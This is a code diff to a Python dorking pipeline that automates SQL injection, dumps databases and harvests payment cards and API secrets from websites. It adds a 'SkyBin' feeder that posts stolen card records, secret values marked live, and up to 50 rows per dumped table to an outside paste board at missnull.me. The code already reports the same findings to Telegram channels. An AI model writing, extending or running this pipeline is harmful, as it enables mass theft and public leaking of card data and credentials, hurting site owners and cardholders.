@@ -196,6 +196,7 @@ from mady_feeder import (
     feed_to_mady_async,
     get_feeder,
 )
+from skybin_feeder import SkyBinFeeder, SkyBinFeederConfig
 from subdomain_enum import SubdomainEnumerator, SubdomainResult, enumerate_subdomains
 from dir_fuzzer import DirectoryFuzzer, DirFuzzResult, fuzz_directories
 from hint_engine import (
@@ -999,6 +1000,22 @@ class MadyDorkerPipeline:
             logger.info(
                 "📦 Auto Dumper v1.0 enabled (inject → dump → parse → report pipeline)"
             )
+
+        # SkyBin Dashboard Feeder — posts findings to missnull.me paste board
+        self.skybin_feeder = None
+        if getattr(self.config, 'skybin_feed', True):
+            try:
+                self.skybin_feeder = SkyBinFeeder(
+                    SkyBinFeederConfig(
+                        enabled=True,
+                        api_url=getattr(self.config, 'skybin_api_url', 'http://127.0.0.1:8082'),
+                    )
+                )
+                logger.info(
+                    "🌐 SkyBin dashboard feeder enabled (findings → missnull.me)"
+                )
+            except Exception as e:
+                logger.warning(f"SkyBin feeder init failed: {e}")
 
         # Mady Bot Feeder — gateway/API keys → channel (where Mady picks them up)
         # Regular reports → channel via TelegramReporter (all dorker output)
@@ -2970,6 +2987,12 @@ class MadyDorkerPipeline:
                                             })
                                         except Exception:
                                             pass
+                                        # Post card to SkyBin dashboard
+                                        if self.skybin_feeder:
+                                            try:
+                                                await self.skybin_feeder.post_card(url, rec)
+                                            except Exception as _sb_c:
+                                                logger.debug(f"SkyBin card post: {_sb_c}")
                                     # Post to Telegram via report_card_data
                                     try:
                                         await self.reporter.report_card_data(url, _card_records)
@@ -3143,6 +3166,18 @@ class MadyDorkerPipeline:
                                             secret.category,
                                             secret.confidence,
                                         )
+                                        # Post to SkyBin dashboard
+                                        if self.skybin_feeder:
+                                            try:
+                                                await self.skybin_feeder.post_secret(
+                                                    url, secret.type, secret.value,
+                                                    category=secret.category,
+                                                    key_name=secret.key_name,
+                                                    confidence=secret.confidence,
+                                                    is_live=is_validated_live,
+                                                )
+                                            except Exception as _sb_e:
+                                                logger.debug(f"SkyBin secret post: {_sb_e}")
                                     else:
                                         logger.info(
                                             f"🗑️ Purged dead secret from DB: {secret.type} from {url[:50]}"
@@ -3914,6 +3949,17 @@ class MadyDorkerPipeline:
                                                         )
                                                     except Exception as e:
                                                         logger.debug(f"storing dump results in DB: {e}")
+                                                # Post SQLi dump to SkyBin dashboard
+                                                if self.skybin_feeder:
+                                                    for _t in parsed.tables_dumped[:10]:
+                                                        try:
+                                                            _rows = parsed.data.get(_t, []) if hasattr(parsed, 'data') else []
+                                                            await self.skybin_feeder.post_sqli_dump(
+                                                                url, _t, _rows[:50],
+                                                                db_type=sqli.dbms or "Unknown",
+                                                            )
+                                                        except Exception as _sb_d:
+                                                            logger.debug(f"SkyBin dump post: {_sb_d}")
                                                 # Sync high-value finds to in-memory state
                                                 if parsed.cards:
                                                     self.found_cards.extend(
@@ -6150,6 +6196,11 @@ class MadyDorkerPipeline:
                 f"Generating dorks and starting cycle..."
             )
 
+            # Start SkyBin feeder background worker
+            if self.skybin_feeder:
+                await self.skybin_feeder.start()
+                logger.info("🌐 SkyBin feeder started — findings will post to missnull.me")
+
             # Start status reporter and hourly export
             status_task = asyncio.create_task(self._status_loop())
             export_task = asyncio.create_task(self._export_loop())
@@ -6295,6 +6346,12 @@ class MadyDorkerPipeline:
         """Stop the pipeline."""
         self.running = False
         self._save_state()
+        # Stop SkyBin feeder (flush remaining batch)
+        if self.skybin_feeder:
+            try:
+                await self.skybin_feeder.stop()
+            except Exception as e:
+                logger.debug(f"SkyBin feeder stop error: {e}")
         # Stop proxy manager background tasks
         if self.proxy_manager:
             await self.proxy_manager.stop()
